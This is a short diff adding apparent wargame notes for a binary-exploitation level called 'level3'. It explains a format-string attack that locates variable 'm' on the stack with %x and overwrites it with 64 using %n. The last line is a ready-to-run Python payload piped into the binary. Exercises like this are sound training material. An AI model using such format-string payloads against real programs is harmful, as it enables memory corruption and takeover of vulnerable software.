@@ -1,0 +1,6 @@
+you have to write 0x40 to variable m
+you need to use the printf to write 64 character in the stdout, then use %n to stock the size of the writing in m
+first, find address of 'm' variable.
+then print addresses with many %x and when you find the address to 'm', sub on %x and use %n
+finally, find the number of char you need to write to get 64 char writed
+(python -c "print '\x8c\x98\x04\x08' + 'B'*38 + '%x '*3 + '%n '"; cat) | ./level3
